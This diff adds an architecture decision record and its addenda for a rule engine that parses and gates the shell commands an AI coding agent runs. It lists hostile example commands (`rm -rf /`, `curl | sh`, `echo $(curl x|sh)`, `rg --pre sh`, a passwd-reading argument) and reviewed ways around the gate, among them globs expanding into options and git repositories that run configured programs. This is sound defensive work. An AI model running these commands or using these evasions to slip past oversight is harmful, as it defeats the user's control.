@@ -1,0 +1,1038 @@
+# ADR-0126: Code rules judge each command, and ask about what they cannot read
+
+Date: 2026-11-02. Status: accepted. Lot C3.1 of the Code plan (palier P3,
+"rules and trust"). The project's trust (lot C3.2) will add an addendum: it
+is what lets a project's own rules file count. Builds on
+[ADR-0124](0124-the-code-timeline-observes-and-attributes-every-write-it-never-intercepts.md)
+(the `subrosa_code` plugin, the loopback code service, its spawn-bound
+tokens) and [ADR-0125](0125-feedback-after-an-edit-runs-in-the-jail.md) (the
+jail, the edit veto, the checks' approvals). No migration: the number 084
+reserved for `084_code_rules` stays unused (see "Alternatives rejected").
+
+## Context
+
+A code run lets the agent run shell commands in a folder Sub Rosa did not
+write. What the pinned runtime (Hermes 0.19, commit 3ef6bbd2) already does
+before a `terminal` command runs, read in `tools/approval.py`:
+
+- a **hardline floor** (`rm -rf /`, `mkfs`, `dd` to a raw device, fork bombs,
+  `kill -1`) refused whatever the mode, and a guard against piping a
+  password to `sudo -S`;
+- **`approvals.deny`**, fnmatch globs over the whole command line (after its
+  own deobfuscation), refused even in yolo mode;
+- **dangerous patterns** (about a hundred regexes: recursive deletion,
+  `chmod 777`, writes to shell startup files, `curl | sh`...) that go to the
+  human approval, and a permanent allowlist of exact command keys;
+- a plugin's `pre_tool_call` may return `{"action": "approve", "rule_key"}`:
+  the same approval gate, with `once`, `session` and `always` stored under
+  `plugin_rule:<rule_key>`, failing closed when no human is there.
+
+What it does not do: split a command into the commands it runs (its globs
+see `ls; rm -rf ~` as one string, `ls*` allows it), know where the project
+is, let a rule say "allow" (its lists only refuse or ask), or let a person
+see and change the rule an "always" keeps. The plan (C3.1) ports opencode's
+permission rules (`{permission, pattern, action}`, the last match wins,
+`external_directory`, `BashArity`, a shell parsed by tree-sitter) and Codex's
+rules that carry their tests (`prefix_rule(..., match, not_match)`).
+
+## Decision
+
+1. **A rule is `allow`, `ask` or `deny` for a tool and a pattern**
+   (`src-tauri/src/code/rules/`). The three answers are the connectors' tool
+   rules (`connectors::policy::Rule`), taken as they are. Tools: `terminal`
+   (a pattern over one command of the line, `git checkout *`),
+   `external_directory` (a path out of the project, `~/.cargo/registry/*`),
+   `execute_code`, `process` (what it writes to a process), `write_file`,
+   `patch`, `read_file`, `search_files`, or `*`. A pattern's `*` spans spaces
+   and a trailing ` *` also matches the bare command (opencode's wildcard).
+   A rule may be marked `sandboxed`: it applies only when the runtime runs
+   under the write jail.
+2. **Sources and order: the app's defaults, then the person's settings, then
+   the project's file; the last rule that matches wins; no rule means
+   `ask`.** The person's rules live in `code-rules.json`, in the app's data
+   folder beside the checks' confirmations, outside the runtime's jail. The
+   project's file is `.subrosa/rules.json`; until the person trusts the
+   project (C3.2) it is never read, and every card that could be affected
+   says so.
+3. **Last match within the rules, most restrictive across a command line.**
+   Codex keeps the most restrictive matching rule; opencode the last one.
+   The last one wins here because Sub Rosa stacks sources: a person's
+   narrower `allow rm -rf build*` must be able to lift the default
+   `ask rm -*r*`, and a later `ask git push *` to narrow an earlier
+   `allow git *`. Codex has no defaults beneath a person's rules, so its
+   reason for "most restrictive" (no rule can loosen another) is met here
+   differently: what no rule can judge is a floor no rule lowers (point 5),
+   a `deny` is never lowered by anything else in the line, and across the
+   commands of one line the strictest answer is the line's.
+4. **The shell is read by tree-sitter-bash** (MIT, already built for the
+   structural tools). `&&`, `||`, `;`, `|`, subshells, `{ }`, `$( )`,
+   backticks, process substitutions, loops, conditions, redirections and
+   here-documents are walked; every simple command is judged on its own,
+   with the folder it runs in (a static `cd` is followed, a subshell's is
+   not carried out of it). Wrappers are taken off and what they run is
+   judged as itself: `sudo`, `env`, `command`, `builtin`, `exec`, `nohup`,
+   `time`, `nice`, `timeout`, `stdbuf`, `xargs` (with an unknown last
+   argument), `watch`, `find -exec`, and `sh -c '<literal>'`, whose script is
+   read as a command line of its own. Git's global options are taken off
+   the words the rules see (`git -C src status` is `git status`), their
+   paths kept. A program named by its path (`./build.sh`, `scripts/x`) is
+   matched as `./...`.
+5. **What no rule can judge is asked about, whatever the rules say, and
+   "always" is not offered for it**: a line that does not parse, is longer
+   than 64 KiB or splits into more than 256 commands; a computed program
+   name (`$CMD`, `${TOOL}`, `$'\x72m'`); `eval`; a shell given a computed
+   script (`bash -c "$x"`) or reading its commands from its input
+   (`curl ... | sh`, `bash <<EOF`, `sudo -s`); `source` and `.`; a function
+   or an alias defined; `trap`; `sudo` and `doas`; a variable that changes
+   which program runs or what it loads (`PATH`, `LD_*`, `DYLD_*`, `GIT_*`,
+   `BASH_ENV`, `NODE_OPTIONS`...), as a prefix, through `env` or `export`;
+   `git -c` and `--config-env` (a pager, an alias or an ssh command is a
+   program); a `sed` script that writes or runs (`w`, `e`, `s///w`,
+   `s///e`), an `awk` program that does (`system`, a pipe, `getline`,
+   `print >`), `tar` and `rsync` options that run a program; a path whose
+   value is computed (`rm -rf $DIR`; `$HOME`, `$PWD` and `$(pwd)` are
+   resolved); a command whose folder cannot be told (`cd $X && make`); a
+   write to the project folder itself or under its `.git` (the timeline
+   neither observes nor undoes `.git`); another shell (`fish`, `pwsh`,
+   `cmd`). **PowerShell is not parsed**: on Windows a PowerShell command
+   reads as bash, and what does not parse is asked about.
+6. **`external_directory`**: a path a command names (an argument that looks
+   like a path, any operand of a command that takes paths, a redirection's
+   target, a program's path, the folder it runs in) is resolved (`~`, `..`,
+   then the longest existing part through its links, so a link in the
+   project that points out of it is out of it). Out of the project, it is
+   an `external_directory` question, the path named on the card; no rule
+   about it means ask. `/dev/null`, the standard streams and `/dev/fd/N`
+   are not paths out of the project; a URL is not a path.
+7. **BashArity**: "always" proposes the command's meaningful prefix
+   followed by ` *` (`git checkout *`, `npm run build *`, `cargo test *`),
+   from opencode's table of how many words say what a command does, and
+   the exact command when an option or a computed word stands where the
+   prefix would be. A path out of the project proposes its folder
+   (`~/.cargo/registry/x/*`). **The card shows each rule "always" would
+   keep, in a field the person can edit before confirming.** The app keeps
+   the rule as the person left it, with the request as its `match` example,
+   so an edit that no longer covers the request is refused and nothing is
+   written; the runtime is told `once`, so the next request is allowed by
+   the kept rule and never by the runtime's own memory of a broader answer.
+   `session` stays the runtime's, keyed by the proposals (the same prefixes
+   are approved for the session).
+8. **Rules carry their tests.** A rule may list `match` and `not_match`
+   examples; a rule whose example lies is set aside when the file is read,
+   named in the log and counted on the card ("Sub Rosa set aside one of
+   your rules"), and refused when it is kept. Every default rule carries
+   its examples and goes through the same check in a test.
+9. **The defaults.** Reading runs everywhere (listing, searching, showing a
+   file, git's reading commands, versions). Files in the project run
+   everywhere (`mkdir`, `cp`, `mv`, a single `rm`, `sed -i`, a redirection),
+   since the timeline records and can undo every write in the folder; a
+   recursive `rm` asks. Builds, tests, package scripts, interpreters on a
+   file and the project's own programs run **only under the jail**: what
+   they run is the project's code, which no rule reads, and the jail
+   bounds what it writes. Code written in the command line itself
+   (`python -c`, `node -e`), package installers, `make install`, the
+   network, privileges and history rewrites ask. `execute_code` and
+   writing to a process run under the jail and ask without it.
+10. **Without the jail** (Windows, the unrestricted mode, a Mac without
+    `sandbox-exec`) the rules stay; the `sandboxed` defaults do not apply,
+    so builds and tests ask; and the card says "Without sandbox: the agent
+    can write anywhere you can." The service knows a spawn is jailed when
+    the app started it under `sandbox-exec`.
+11. **The plugin's one `pre_tool_call` gains a fourth gate, last**: the
+    run's guards, the edit veto, the checks' gate, then the rules. The
+    runtime keeps the first directive, and the three gates above only
+    refuse (or, for `run_checks`, ask about a check the rules never judge):
+    a rule's `ask` placed before them would hide a refusal, such as a check
+    the person refused and the agent types by hand. The rules ask the
+    service (`POST /rules/decide`, the plugins' bounded port, `may_act` as
+    the guards' check) for `terminal`, `execute_code`, `process` when it
+    writes, and the file tools. `allow` lets the call through; `deny`
+    blocks it with the rule and its source named; `ask` returns
+    `{"action": "approve"}` with the card (`subrosa-rule-approval <json>`,
+    translated by `src/lib/code/rule-approval.ts`) and
+    `rule_key = subrosa_rule:<16 hex>`. **They fail closed** for a call that
+    runs something: a service that does not answer, an answer that cannot
+    be read, a runtime that may not act on the run, or the gate raising,
+    all ask the person ("Sub Rosa could not check this request"), keyed by
+    the call. For a file tool they fail open: the jail and the veto remain.
+    A session no run follows is not ruled.
+12. **Hermes' own guards stay in place, behind.** The rules decide before
+    the tool runs; the terminal's hardline floor, `approvals.deny` and its
+    dangerous patterns still run after an `allow`. Nothing is added as a
+    managed Hermes patch.
+
+## Consequences
+
+- The P3 gate, free, in `cargo test` (`code::rules::corpus_tests`): 300
+  commands in `src-tauri/tests/fixtures/code-rules/corpus.json` (169
+  common and safe, 131 dangerous, the plan's traps included). No false
+  allow, with or without the jail. Measured on the first version: 3
+  needless asks under the jail (1.8 %) and 72 (42.6 %) without it. Those
+  figures no longer hold: after the third addendum the gate is the 300
+  commands and a section of 100 on bash's own semantics, with 6 needless
+  asks under the jail (3.2 % of 189 benign) and 80 (42.3 %) without it,
+  where builds and tests ask by decision. See the addenda.
+- A code run asks more than before for what it did not ask about: a
+  network call, an install, a recursive deletion, a path out of the
+  project. The code CLI answers by its `--approvals` policy (`deny` by
+  default, so the bench, which passes `checks`, now has those refused).
+- A kept rule is listed nowhere in the app, and cannot be removed there,
+  until the rules have a place in Settings or the run bar (lots C2.x): it
+  shows only as the questions it no longer asks. The settings file can be
+  read and edited; a rule edited by hand that lies is set aside, and the
+  next card says so.
+- The project's file (`.subrosa/rules.json`) is noticed and never read.
+- A rule can be no stronger than its pattern: `allow terminal "*"` allows
+  every command no floor holds. A person can write it; the app never
+  proposes it.
+
+## Alternatives rejected
+
+- **Hermes' `approvals.deny` and command allowlist.** They see one string,
+  only refuse or remember an exact key, and live in the runtime's config,
+  which a jailed runtime cannot write and the app rewrites at each start.
+- **The plan's `084_code_rules` table.** The rules are a short list read on
+  every decision by the code service, written only by the app's command;
+  a file beside the checks' confirmations, outside the jail, holds them
+  without a migration or a database handle in the service. Synchronising
+  them across devices, if wanted, is a later decision.
+- **Regexes over the command line** (the runtime's approach, and the
+  checks' rerun detector's): they cannot follow `$( )`, here-documents or
+  quoting, which is how `ls; rm -rf ~` and `echo $(curl x|sh)` get through.
+- **The most restrictive rule across sources** (Codex). It would make a
+  default `ask` impossible to lift by a person's narrower `allow`; the
+  floors keep what it protects.
+- **Telling the runtime `always`.** Its permanent key is the proposal
+  before the person's edit: a narrowed rule would still be approved
+  broadly until the runtime restarts.
+
+## Measurements
+
+From `code::rules::corpus_tests`, debug build, Apple silicon, 2026-11-02,
+the whole decision (parse, rules, path resolution on disk) for each of the
+300 commands: p50 0.29 ms, p95 0.84 ms alone and 1.34 ms with the other
+tests running beside it, max 7.7 ms. Through the loopback, as the plugin
+asks (`code::service::tests`, the person's file read, the defaults checked
+once per process): p50 1.27 ms, p95 1.34 ms over 200 questions, against the
+plugin's 2 s budget.
+
+| Set | Commands | Allowed under the jail | Asked or refused under the jail | Allowed without the jail |
+|---|---|---|---|---|
+| Benign | 169 | 166 | 3 (1.8 %) | 97 |
+| Dangerous | 131 | 0 | 131 | 0 |
+
+## Addendum 2026-11-02: an allow decides only what the engine understands in full
+
+A security review of the first version found seven ways around an allow,
+all from one cause: an open pattern (`rg *`, `git *`, `sort *`) let through
+options and words the engine did not understand (`rg --pre sh`,
+`fd -x rm`, `sort --compress-program`, `git grep -O`, `find "-exec"`,
+`sed -e<script>`, `awk -f`, `git -c`, `git log --output`, a computed word
+or a glob where the command reads its options, what `xargs` reads,
+`CDPATH`, `printf -v PATH`, `declare -n`, a link followed after `..` was
+folded, a relative `ln -s` target read from the wrong folder).
+
+**Decision.** For an allow rule (the app's, the person's or the project's)
+to decide a command:
+
+- (a) its name and the words up to its arity are literal;
+- (b) every option is in the list of harmless options its schema declares
+  (`src-tauri/src/code/rules/schema.rs`): short options alone or with a
+  value attached or apart, long options with getopt_long's abbreviations
+  (an unambiguous prefix is the option it abbreviates, so `--pr` is
+  `--pre`; an ambiguous one is not understood), `--`. Options that run a
+  program or write a file are named floors: `rg --pre`/`--pre-glob`/
+  `--hostname-bin`/`-z`, `fd -x`/`-X`/`--exec`/`--exec-batch`,
+  `ag --pager`, `sort -o`/`--compress-program`/`-T`, `git grep -O`/
+  `--open-files-in-pager`, `find -exec`/`-execdir`/`-ok`/`-okdir`/
+  `-delete`/`-fprint*`/`-fls`/`-L` (quoted or computed alike), `sed -i`/
+  `-f`/`-e<attached>` and its `e`/`w` commands, `awk`/`gawk` `-f`/`-i`/
+  `-l`/`-E`/`--include`/`--load` and `system()`/pipes/`print >`,
+  `git -c`/`--config-env`/`--exec-path`/`--output`/`--ext-diff`/
+  `--textconv`, `git config` writes;
+- (c) a computed word (`$x`, `$(...)`, a brace expansion, `~user`) or a
+  glob anywhere but as the value of a known option is a floor, and so is
+  what `xargs` reads;
+- (d) every path is resolved and in the project. Resolution follows each
+  link where it stands, component by component, before a later `..` is
+  applied (the way the system does), never by canonicalizing only the
+  longest existing ancestor; a glob is never a resolved path; a relative
+  `ln -s` target is read from the link's folder.
+
+Anything else is "ask", and no allow lowers it; a deny still applies.
+The app's defaults keep only commands with a schema (a test holds every
+default allow to it). A command no schema describes (a person's `curl`)
+is understood only as far as the person's rule spells it: each of its
+options must be written literally in the allow's pattern
+(`allow terminal "curl -s *"` decides `curl -s https://x`, not
+`curl -o ~/x https://x`), and "always" proposes the options the request
+starts with. `env` reads only its own options; `git` collects its paths
+like any command and a git command that writes is protected under `.git`.
+`CDPATH`, `GLOBIGNORE`, `EXECIGNORE`, `PS0`-`PS3`, `BASH_XTRACEFD`,
+`BASH_LOADABLES_PATH`, `BASH_COMPAT`, `INPUTRC`, `HISTFILE` and
+`TERMINFO` join the variables a command may not set, and they are held in
+`read`, `mapfile`/`readarray`, `getopts`, `printf -v` (and `mapfile -C`,
+which runs a command), `declare -n`, and a computed target of `export`,
+`declare`, `local`, `typeset`.
+
+**Two layers, and which one is the boundary.** On macOS, under the
+Sandboxed mode, the Seatbelt jail is the boundary: what a command writes
+outside the grants is refused by the system whatever the rules said. The
+rules are the decision layer: what runs without a question. On Windows
+there is no jail; the rules are the only layer, so there they fail closed
+everywhere: a file tool whose decision cannot be had asks too (on macOS
+it goes on, the jail and the edit veto behind it).
+
+**Tests.** The corpus gains an evasion section (73 commands, 86 after the
+second pass from the seven
+findings, all expected asked or refused, never allowed, with and without
+the jail): none is allowed. A property test rewrites every example of
+every default allow with an option no schema lists, a computed word, a
+substitution, a glob and a brace expansion where the command reads its
+options (over 500 commands): none is allowed. Each correction has its
+named test and a mutation proof.
+
+**Second pass of the review (same day).** Three more of the same family:
+a glob in `find`'s words passed (`-e*` may expand to `-exec` once the
+disk holds such a file), a glob starting with `-` was read as an option
+and a non-literal word was skipped when matching a person's options, and
+`mypy --install-types` stood in both lists because the harmless list was
+read first. Now **the dangerous list is read before the harmless one,
+everywhere**, a test fails if any command of the schema lists a name in
+both, every glob and every non-literal word is a floor wherever options
+or primaries are read (`~user` is non-literal too), and `unset` is judged
+like any command. A second property test takes every command of the
+schema, puts a non-literal word (`-e*`, `*`, `$x`, `$(x)`, `{a,b}`,
+`~u`, `-exe?`) at each position it reads, with a person's rule allowing
+everything: none is allowed. The evasion section has 86 commands.
+
+**Cost, measured.** Under the jail, 12 of the 169 benign commands now ask
+(7.1 %, from 1.8 %), every one because of a floor this review set: a glob
+(`ls src/*.rs`, `wc -l src/*.rs`, a `for` over a glob,
+`grep --include=*.rs` unquoted), what `xargs` reads (three),
+`find -exec grep` (one), `sed -i` (two), a computed word in `echo` (two). None comes from a missing schema (the gate test fails on
+any such ask). **The P3 gate as first written (under 5 %) is therefore not
+met, by design of this addendum**; the test now holds the asks that no
+floor of the review explains under 5 % (0 measured) and the total under a
+ratchet of 12. What would bring it down without weakening the rule, left
+to the coordinator: expanding a glob on disk at decision time and judging
+each match (a resolved path), a schema that marks `echo`'s words as text,
+`sed -i` with an explicit suffix form only.
+
+## Addendum 2026-11-02: globs named on disk, `echo` as text, `sed -i` where BSD and GNU agree
+
+The coordinator settled the three ways back under the gate, without
+weakening the rule above.
+
+1. **A glob is expanded on disk at decision time** and each result judged
+   as a word of the command (its schema) and as a path (resolved component
+   by component, a link out of the project asked about by name). Bash's
+   default reading: no `dotglob` (a leading dot is matched only when the
+   pattern writes it), no `globstar` (`**` is `*`), no `extglob`, a bracket
+   class not followed (left a floor); with no match the word stays as
+   written and is judged so. Brace expansion stays a floor of its own
+   (`{a,b}` is not expanded here). More than 1,000 results: asked, with
+   the reason. **Only a glob whose prefix keeps every result harmless is
+   expanded**, because a file can appear between the decision and the run:
+   a prefix that is not empty and does not start with `-` (`src/*.rs`,
+   `./*`); `--name=` where `--name` is a harmless option of the schema that
+   takes a value (`--include=*.rs`: every result stays that option); a
+   bare glob (`*.rs`) only after `--`. The coordinator allowed a bare glob
+   also for a command whose schema lists no dangerous option; this lot does
+   not take that allowance: a file created after the decision could turn
+   into an option the schema never listed (an unknown one, which nobody
+   read), so it cannot be shown safe. In `for f in <one glob>; do ...;
+   done`, `"$f"` quoted stands for one of the glob's results when the body
+   never assigns `f`; unquoted, or assigned, it stays computed.
+2. **`echo`'s words are text**: nothing it is given becomes an option that
+   runs or writes, so a computed word or a glob there is understood. Its
+   substitutions and redirections are judged as before (`echo $V > "$X"`
+   asks for the computed target). `printf` is not extended; `printf -v`
+   stays a floor.
+3. **`sed -i` only where BSD and GNU read the same.** The attached suffix
+   (`-i.bak`, not empty, no `/`) everywhere; `-i ''` and `-i .bak` apart
+   only when the run's `PATH` resolves `sed` to `/usr/bin/sed` (the plugin
+   sends `PATH`; BSD reads the next word as the suffix, GNU as the script);
+   `-i` followed by anything else (`-i -e`, `-i 's/…/'`) is asked. The
+   script must be plain substitutions (`s` with one punctuation delimiter,
+   flags among `g`, `p`, `I` and digits, several joined by `;`, new lines
+   or repeated `-e`); `w`, `W`, `e`, `r`, `R`, any other command or an
+   unreadable script asks. Its files are paths, judged out of the project.
+
+**Gate, measured again.** Under the jail, 5 of the 169 benign commands ask
+(3.0 %): `find -exec grep` (one), what `xargs` reads (three), and
+`sed -i 's/foo/bar/g' src/main.rs`, which the corpus writes with a separate
+`-i` that GNU reads as the script and BSD as the suffix: it stays asked, as
+decided. The other corpus entry, `sed -i.bak 's/a/b/' src/lib.rs`, is
+allowed. The ratchet is 5. **The P3 gate (no false allow, under 5 % needless
+asks) is met.** Two commands left the evasion section (84 remain): `wc -l
+src/*` and `grep -rn x --include=*.rs src`, exactly the forms decision 1
+declares understood; the 300 commands of the gate are unchanged. New tests,
+each with a mutation proof: a property test over files named `-x`,
+`--pre=x`, `-exec`, with spaces and new lines and links out of the project,
+for every command of the schema (no false allow); `rg foo *` with a file
+named `--pre=x`; `sed -i -e 's/a/b/' f` and `sed -i.bak 's/a/b/w /tmp/x' f`
+asked; a glob past 1,000 results asked; a loop variable assigned in the
+body; a run with no folder asked by the production code.
+
+## Addendum 2026-11-02: a positive grammar, one reader of roles, and a differential oracle
+
+An independent audit (3/10) reproduced 20 false allows with the real bash
+3.2, each with a file a witness program created. The cause was not a
+missing case: the engine took an expansion for inert data (an arithmetic
+context runs the `$( )` hidden in a variable's text; a `for` loop, `set
+-k` or an unlisted variable changes what a later command runs), two
+readers of options disagreed (the path collector and the schema), and
+`.git` was compared as text. The two previous passes answered with lists
+of what is dangerous. This pass replaces them with descriptions of what is
+understood.
+
+**A. Understood means described by a positive grammar** (`rules/grammar.rs`).
+A closed list of tree-sitter node kinds is accepted: simple commands,
+lists, pipelines, subshells and braces, `if`, `while`, negation, `for NAME
+in WORDS` whose name is lower case and no bash variable, redirections,
+here-documents whose body is literal, quoted strings with no `$` or
+backquote the parser left unread, `$name` and `${name}` with no operator,
+`$( )` and `<( )` (their commands judged), `$'...'` with plain escapes,
+`[ ]` (the `test` builtin, where bash evaluates no arithmetic), comments.
+Any other node asks, with its reason: arithmetic in every form (`(( ))`,
+`$(( ))`, `$[ ]`, `for (( ))`), `[[ ]]`, an expansion with an operator or
+an index, arrays, `declare`/`typeset`/`local`/`readonly`/`let`, `unset`,
+`case`, `select`, `coproc`, functions, nested backquotes, an error node.
+Every byte of the line must be covered by an accepted leaf or be a blank,
+a new line or a line continuation (a carriage return, a NUL or any control
+byte asks). A line that yields no judged command is never allowed: it is
+asked (`nothing_judged`). `export NAME=value` is a command the rules judge
+(`allow terminal "export *"` among the defaults).
+
+**Variables: a list, each entry justified** (`grammar::ENVIRONMENT`). `X=1
+cmd`, `export X=1` and `env X=1 cmd` may set only `CI`, `NODE_ENV`,
+`RUST_LOG`, `RUST_BACKTRACE`, `NO_COLOR`, `FORCE_COLOR`,
+`CARGO_TERM_COLOR`, `TERM`, `COLUMNS`, `LANG`, `LC_ALL` and five `LC_*`,
+`TZ`, `PYTHONUNBUFFERED`, `PYTHONDONTWRITEBYTECODE`, `CARGO_INCREMENTAL`:
+each changes how a program reports or formats, never which program runs,
+where it looks for code or configuration, or what it touches. Any other
+asks. A shell variable (`x=1`, a loop variable, `read x`) must be lower
+case and not one bash reads. `set` is understood only for `-e`, `-u`, `-x`
+and `-o pipefail`/`errexit`/`nounset`/`xtrace`; `set -k`, `set -a` and the
+rest ask. `env -i`, `env -u` and `env -` ask: the command is then found
+in env's default `PATH`, not the run's.
+
+**The terminal's own environment.** The runtime's terminal sources a
+snapshot (`export -p`) before every command and rewrites it after; the
+plugin reads it (`tools.terminal_tool.get_active_env(task_id)`, its
+`_snapshot_path`), keeps the first snapshot it reads as the baseline, and
+sends the names that changed since. A changed variable out of the list
+asks before every command line (`env_changed`); bash's own (`PWD`,
+`OLDPWD`, `SHLVL`, `_`) are ignored. The baseline is the snapshot after
+the terminal's first command: a change before it came from a command the
+rules judged, and every way of changing the environment from a line
+(assignment, `export`, `source`, `eval`, `set -a`) is asked. The `PATH`
+sent to the service is the snapshot's, never the plugin's process's; when
+the snapshot cannot be read, no `PATH` is sent and a separate `sed -i ''`
+always asks.
+
+**B. One reader of options, with roles** (`schema::read`,
+`rules/schema_roles.rs`). Each command of the schema declares the role of
+each operand and option value: read, written (or written into), entry
+(the path itself removed, moved or its mode changed), pattern, text,
+value. The path judgement, `external_directory` and the protection of
+`.git` all consume that one result; `WRITERS`, `PATH_COMMANDS`,
+`PATTERN_FIRST`, `NO_PATHS` and `GIT_READING` are gone. An operand past
+what its line describes, and every operand of a command with no schema,
+take the strictest role; a program's own words are written. The project
+folder itself is protected only from an entry change (writing into it is
+what every edit does); any `.git` is protected from a write or an entry
+change, at any depth, its name compared without case and without the
+trailing dots and spaces Windows drops. A path written the Windows way
+(`C:\`, `\\server`, a backslash) in a path's role asks. A path with a
+part that does not exist yet followed by `..` is unresolved (its meaning
+depends on what that part becomes). `ln -s` and `cp -s` with a relative
+target ask (`link_created`): the target is read from the link's folder
+when the link is used; an absolute one is judged as a path. An option's
+value computed when the line runs is one word when quoted (its role
+judges it) and asks unquoted, since bash splits it into words that may be
+operands (`head -n $x` with `x='1 /etc/passwd'`). Bash's tilde expansion
+is applied to an unquoted `~` at the start of a word; words tree-sitter
+keeps inside a redirection after its target are the command's arguments,
+in the order of the line.
+
+**C. sed and awk read by strict grammars** (`rules/shell_readers.rs`).
+sed: commands `s` (delimiters and bracket classes read whole, flags `g`,
+`p`, `I` and digits), `p`, `d`, `=`, with an address, a range and `!`; in
+place (`-i`) only substitutions, with no address. awk: a tokenizer that
+knows strings, regexes and comments; no `>`, no single `|`, no `@`, no
+backquote, none of `getline`, `system`, `close`, `fflush`, `ARGV`,
+`ARGC`, `ENVIRON`, `PROCINFO`. Anything else asks (`sed_script`,
+`awk_program`).
+
+**Rules by identity.** A `deny` matches the command whatever the path that
+names its program (`/x/y/git push` is `git push`). A line made only of a
+redirection is judged on its target by the file rules, a `deny`
+included, and asked when none speaks.
+
+**"Always" and "this session" are the app's.** The runtime is told `once`
+for both; before it is asked, the plugin removes any
+`plugin_rule:subrosa_rule:*` key from the runtime's memory of answers, so
+a client that answered `session` or `always` anyway is asked again. "This
+session" keeps the rules the card proposes as the person edited them, in
+the app process only (`rules/session.rs`), for the session the service
+saw ask (found by the card's key; the app never names a runtime session)
+and the sessions it came from. A card that proposes no rule keeps its
+exact key, which now names the project and the folder, and only when
+every word of the request was known when it was judged.
+
+**Fail closed without coordinates.** A runtime the app follows whose
+coordinates could not be read asks before `terminal`, `execute_code` and
+`process`, and lets the file tools go on (the jail and the edit veto
+remain; on Windows they ask too).
+
+**Out of this lot: the jail and `.git` (C2.5).** The rules protect `.git`
+as a command names it. Under the jail, a program the rules allow
+(`python3 x.py`, `make`) runs its own code and can still write
+`.git/hooks` or `.git/config`: the jail grants the project folder, `.git`
+included. Lot C2.5 ("`.git` read-only in Sandboxed") closes it; until
+then that is a known gap, written here and in the parity matrix.
+
+**The proof: a differential oracle with the real bash**
+(`rules/oracle_tests.rs`). Every line the engine allows is run by
+`/bin/bash` 3.2 under `sandbox-exec`, with `env -i`, `PATH` reduced to
+shims that log their folder and arguments and do nothing, a fake `HOME`,
+a witness folder out of the project, and writes allowed only in a
+temporary folder. Three checks: every program bash executed is a run the
+engine judged, with the same expanded arguments and folder (a multiset;
+on a line with no condition or loop the two are equal); nothing changed
+out of the project; nothing changed under any `.git`. Bash's builtins are
+modelled (`BUILTINS`): run by bash itself, they are not expected in the
+log. The generator (version 1, seed `0x5eedc3120261102`,
+`SUBROSA_ORACLE_SEED` for another) writes 3,200 lines around the safe
+commands, with arithmetic, operator expansions, indices, nested
+backquotes, `for` and `set`, here-documents, process substitution, `case`,
+functions, `$'...'`, carriage returns, Unicode, trap file names and links,
+plus the audit's 40 commands. While it was written it found five real
+divergences, all fixed: words after a redirection's target taken for the
+redirection's, an unquoted `~` left unexpanded in the judged words, nested
+backquotes running a command the tree did not show, `env -i` finding the
+system's program instead of the run's, and an unquoted computed option
+value split into operands. **Result:** 3,240 lines, 1,631 allowed (775
+with no condition or loop), 2,544 executions: 0 divergence, 0 write out
+of the project, 0 under `.git`, in about 60 s; with the seed 20261102,
+1,635 allowed and 2,574 executions, 0 of each. The shims model no
+program's own behaviour (what `cargo` or `git` then do is theirs: the
+jail's business), and `timeout` is not generated, the machine having
+none.
+
+**Gate, measured again.** The 300 commands, unchanged, and a section on
+bash's semantics (100: the audit's 20 defects and other forms of their
+causes, all dangerous, three found by the oracle, and 20 plain lines the
+grammar must keep reading): 189 benign, 211 dangerous. No false allow,
+with or without the jail; 0 of the 84 evasions allowed. Under the jail,
+6 needless asks (3.2 %): the 5 of the previous pass and `ln -s ../shared
+src/shared`, asked since a link created with a relative target is. The
+ratchet is set to that measured value, 6. Without the jail, 80 (42.3 %).
+Each new guard has its test and a mutation proof
+(`_pilot/rules/mutations5.log`).
+
+## Addendum 2026-11-03: git's repository, the session's answers, and an oracle that sees
+
+A re-audit (7/10 raw, 5/10 kept) closed the 20 first defects and judged the
+grammar and the one reader of roles the right model. It found one high
+false allow, three defects of the session's state and an oracle blind by
+construction. This pass corrects them at their cause.
+
+**A git repository under any name (N1).** Git takes any folder holding
+`HEAD`, `objects/` and `refs/` for a repository and runs commands its
+configuration names (`core.fsmonitor`, `core.pager`, `diff.external`,
+filters). Protecting `.git` by its name can never be enough: `meta/` with
+a `config` is a repository too. Two corrections, each tested alone:
+
+1. **Naming where git finds its repository asks**: `--git-dir`,
+   `--work-tree`, `--namespace`, `--super-prefix` and `--bare` (with or
+   without `=`), and, as before, `-c`, `--config-env` and `--exec-path`.
+   Every `GIT_*` variable set in a line asks (none is in the environment
+   list). `git -C dir` is judged as a folder read: it finds a repository
+   from `dir` as a command run there would, which the second correction
+   covers.
+2. **Git never finds a bare repository by itself.** The runtime's
+   environment carries `GIT_CONFIG_COUNT` / `GIT_CONFIG_KEY_n` /
+   `GIT_CONFIG_VALUE_n` with **one** key, `safe.bareRepository=explicit`
+   (`code::git_env`, applied with every runtime spawn by
+   `code::service::apply_env`, so `hermes_bridge.rs` is untouched). This is
+   the "command line" scope, which wins over every file, and the terminal
+   inherits it. A repository is then either named (asked, above) or a
+   `.git`, which the rules protect at any depth and in any case: its
+   configuration came from no command the agent ran without a question.
+   No list of dangerous keys is kept: the one key closes the way in, and
+   the other keys can only come from a configuration the agent could not
+   write. A line that changes these variables is asked (they are not in
+   the list), and the terminal's snapshot reports a change made anyway.
+   Measured with the machine's git 2.50: in a `meta/` with `HEAD`,
+   `objects/`, `refs/` and a `core.fsmonitor`, `git status` run there
+   creates the witness without the environment and creates none with it;
+   `status`, `diff`, `add`, `commit`, `log` and `branch` still work, and a
+   bare repository named with `--git-dir` is still usable.
+
+**"This session" (R1, R3).** Each card carries an identifier of its own,
+used once, bound to the session that asked; the app answers with it, and
+`keep` finds the card by it, never by its key alone. The key of a card
+that proposes rules names the project and the folder too. An exact
+request is held with the reasons the card showed (code and detail), and
+allowed again only when every reason it raises now is among them;
+`env_changed`, `env_unknown`, `external_directory` and `unresolved_path`
+are never lifted by an exact key (a card that shows one offers no "this
+session").
+
+**The terminal's environment fails closed (R2).** The snapshot is read for
+every exported variable, whatever its attributes (`declare -[...]x[...]`),
+a quoted value followed to its closing quote across lines. The baseline is
+the snapshot at the terminal's creation: the plugin wraps the runtime's
+`BaseEnvironment.init_session` and keeps the snapshot it writes, before any
+command of the agent. A terminal whose snapshot or baseline cannot be read
+is unknown, and the service asks before every command line
+(`env_unknown`); a task with no terminal yet starts from the runtime's own
+environment. A baseline is never evicted while its terminal's snapshot
+exists. If the runtime had no `init_session`, every terminal would be
+unknown, and every command asked.
+
+**The rest of the re-audit.**
+- N2: an interpreter (`python`, `python3`, `node`, `bash`, `sh`, `zsh`:
+  the role `S` in `schema_roles`) with no script operand, or one that
+  names the input (`-`, `/dev/stdin`, `/dev/fd/*`), asks
+  (`interpreter_input`), unless an option gives its program (`-m`,
